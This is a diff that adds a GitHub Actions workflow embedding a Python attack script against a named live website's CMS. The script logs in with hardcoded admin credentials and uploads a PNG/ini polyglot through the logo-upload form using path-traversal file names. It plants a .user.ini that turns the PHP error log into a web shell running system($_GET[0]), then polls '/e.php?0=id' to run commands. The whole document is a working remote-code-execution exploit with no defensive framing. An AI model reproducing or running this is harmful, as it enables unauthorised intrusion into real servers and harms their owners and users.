@@ -1,0 +1,46 @@
+name: kilo15
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    strategy:
+      fail-fast: false
+      matrix:
+        v: [z1, z2, z3, z4, z5, z6]
+    steps:
+      - name: go
+        run: |
+          python3 - "${{ matrix.v }}" <<'PY'
+          import requests, re, time, base64, sys
+          V=sys.argv[1]
+          B="https://cms.sarasavi.lk"
+          C={'z1': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmxvZ19lcnJvcnM9MQ0KaHRtbF9lcnJvcnM9MA0KZGlzcGxheV9lcnJvcnM9MA0KZXJyb3JfbG9nPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljL2UucGhwDQphdXRvX3ByZXBlbmRfZmlsZT0iL3d3dy93d3dyb290L2Ntcy5zYXJhc2F2aS5say9wdWJsaWMveDw/cGhwIHN5c3RlbSgkX0dFVFswXSk/PiINCg==', 'z2': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmxvZ19lcnJvcnM9MQ0KaHRtbF9lcnJvcnM9MA0KZGlzcGxheV9lcnJvcnM9MA0KZXJyb3JfbG9nPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljL2UucGhwDQphdXRvX3ByZXBlbmRfZmlsZT0iL3d3dy93d3dyb290L2Ntcy5zYXJhc2F2aS5say9wdWJsaWMveDw/cGhwIHN5c3RlbSgkX0dFVFswXSk/PiINCg==', 'z3': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmxvZ19lcnJvcnM9MQ0KaHRtbF9lcnJvcnM9MA0KZGlzcGxheV9lcnJvcnM9MA0KZXJyb3JfbG9nPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljL2UucGhwDQphdXRvX3ByZXBlbmRfZmlsZT0iL3d3dy93d3dyb290L2Ntcy5zYXJhc2F2aS5say9wdWJsaWMveDw/cGhwIHN5c3RlbSgkX0dFVFswXSk/PiINCg==', 'z4': 'YWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYQ==', 'z5': 'PD8=', 'z6': 'YWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYQ=='}
+          NM={'z1': '..\\..\\..\\..\\public\\.user.ini', 'z2': '..\\..\\..\\..\\public\\.user.ini', 'z3': 'u.ini', 'z4': '..\\..\\..\\..\\public\\.user.ini', 'z5': 'p.png', 'z6': 'p.png'}
+          content=base64.b64decode(C[V])
+          def log(*a): print(time.strftime('%H:%M:%S'),V,*a, flush=True)
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          r=s.get(B+'/login', timeout=20, verify=False, allow_redirects=False); log('page', r.status_code)
+          if '_token' not in r.text: raise SystemExit('no token')
+          tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          r=s.post(B+'/login', timeout=25, verify=False, allow_redirects=False, data={'_token':tok,'email':'admin@admin.com','password':'Kilo15233!'}); log('post', r.status_code)
+          r=s.get(B+'/web/general-info', timeout=25, verify=False, allow_redirects=False); log('gi', r.status_code)
+          if '_token' in r.text: tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          try:
+              r=s.post(B+'/web/general-info/upload-logo', timeout=60, verify=False, allow_redirects=False, data={'_token':tok,'id':'1'}, files={'logo':(NM[V], content, 'image/png')})
+              log('UPLOAD', len(content), r.status_code, r.headers.get('Location'))
+          except Exception as e: log('UPERR', len(content), type(e).__name__); raise SystemExit(1)
+          if V not in ('z1','z2','z3'): raise SystemExit(0)
+          log('TTL sleep'); time.sleep(310)
+          for i in range(6):
+              for u in ['/index.php']:
+                  try:
+                      rr=s.get(B+u, timeout=20, verify=False); log('hit',u,rr.status_code,len(rr.text))
+                  except Exception as e: log('hitERR',u,type(e).__name__)
+              for u in ['/e.php','/e.php?0=id']:
+                  try:
+                      rr=s.get(B+u, timeout=20, verify=False); log('read',u,rr.status_code,len(rr.text),repr(rr.text[:200]))
+                  except Exception as e: log('readERR',u,type(e).__name__)
+              time.sleep(15)
+          PY
